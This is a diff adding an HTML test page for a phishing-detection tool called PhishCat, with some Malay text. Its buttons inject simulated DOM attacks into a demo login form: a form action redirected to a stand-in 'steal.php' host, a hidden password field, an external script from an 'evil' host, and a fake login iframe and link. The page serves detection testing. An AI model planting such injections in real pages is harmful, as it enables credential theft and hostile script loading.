@@ -1,0 +1,159 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>PhishCat - Attack Simulation Sandbox</title>
+    <link rel="stylesheet" href="style.css">
+    <style>
+        .sim-container {
+            max-width: 600px;
+            margin: 100px auto 40px;
+            padding: 30px;
+            background: white;
+            border-radius: 15px;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.1);
+        }
+        .sim-btn-group {
+            display: flex;
+            flex-direction: column;
+            gap: 12px;
+            margin-top: 20px;
+        }
+        .attack-btn {
+            padding: 12px;
+            border: none;
+            border-radius: 8px;
+            background: #e63946;
+            color: white;
+            font-weight: bold;
+            cursor: pointer;
+            transition: 0.2s;
+        }
+        .attack-btn:hover {
+            background: #c1121f;
+        }
+        .demo-form {
+            padding: 20px;
+            border: 2px dashed #cbd5e1;
+            border-radius: 10px;
+            margin-bottom: 20px;
+        }
+        .demo-form input {
+            width: 100%;
+            padding: 10px;
+            margin: 8px 0;
+            border: 1px solid #ccc;
+            border-radius: 6px;
+        }
+    </style>
+</head>
+<body>
+
+    <header class="navbar">
+        <div class="logo">🐱 PhishCat Security</div>
+        <nav>
+            <a href="index.html">Home</a>
+            <a href="evaluation.html">Evaluation</a>
+        </nav>
+    </header>
+
+    <div class="sim-container">
+        <h2>⚠️ Controlled Attack Sandbox</h2>
+        <p>Gunakan butang di bawah untuk menyuntik serangan DOM secara dinamik dan uji respon PhishCat.</p>
+
+        <hr style="margin: 20px 0; border: none; border-top: 1px solid #eee;">
+
+        <!-- Borang Demo Sah -->
+        <form id="loginForm" action="index.html" class="demo-form">
+            <h3>Legitimate Login Form (Baseline)</h3>
+            <label>Username</label>
+            <input type="text" placeholder="Enter username">
+            <button type="button" style="padding: 8px 15px;">Login</button>
+        </form>
+
+        <div id="simulationArea"></div>
+
+        <!-- Pemicu Serangan -->
+        <h3>Attack Scenarios:</h3>
+        <div class="sim-btn-group">
+            <button class="attack-btn" onclick="injectFormActionChange()">
+                1. Change Form Action to Untrusted Domain
+            </button>
+            <button class="attack-btn" onclick="injectPasswordField()">
+                2. Inject Hidden Password Field
+            </button>
+            <button class="attack-btn" onclick="injectUntrustedScript()">
+                3. Inject External Untrusted Script
+            </button>
+            <button class="attack-btn" onclick="injectUntrustedIframe()">
+                4. Inject External Untrusted Iframe
+            </button>
+            <button class="attack-btn" onclick="injectUntrustedLink()">
+                5. Inject External Untrusted Hyperlink
+            </button>
+        </div>
+    </div>
+
+    <!-- Script Simulasi Serangan -->
+    <script>
+        function injectFormActionChange() {
+            const form = document.getElementById("loginForm");
+            form.setAttribute("action", "https://malicious-phishing-site.com/steal.php");
+            console.log("[Simulation] Form action modified!");
+        }
+
+        function injectPasswordField() {
+            const form = document.getElementById("loginForm");
+            const newPass = document.createElement("input");
+            newPass.type = "password";
+            newPass.placeholder = "Injected Password Field";
+            form.appendChild(newPass);
+            console.log("[Simulation] Password field injected!");
+        }
+
+        function injectUntrustedScript() {
+            const script = document.createElement("script");
+            script.src = "https://untrusted-analytics-evil.com/tracker.js";
+            document.body.appendChild(script);
+            console.log("[Simulation] Untrusted script injected!");
+        }
+
+        function injectUntrustedIframe() {
+
+    const area = document.getElementById("simulationArea");
+
+    const iframe = document.createElement("iframe");
+
+    iframe.src = "https://fake-login.invalid/frame";
+    iframe.width = "100%";
+    iframe.height = "120";
+    iframe.style.marginTop = "15px";
+
+    area.appendChild(iframe);
+
+    console.log("[Simulation] Untrusted iframe injected!");
+}
+
+function injectUntrustedLink() {
+
+    const area = document.getElementById("simulationArea");
+
+    const link = document.createElement("a");
+
+    link.href = "https://fake-phishing.invalid/login";
+    link.textContent = "Click here to verify your account";
+    link.target = "_blank";
+
+    link.style.display = "block";
+    link.style.marginTop = "15px";
+    link.style.fontWeight = "bold";
+    link.style.color = "red";
+
+    area.appendChild(link);
+
+    console.log("[Simulation] Untrusted hyperlink injected!");
+}
+    </script>
+</body>
+</html>
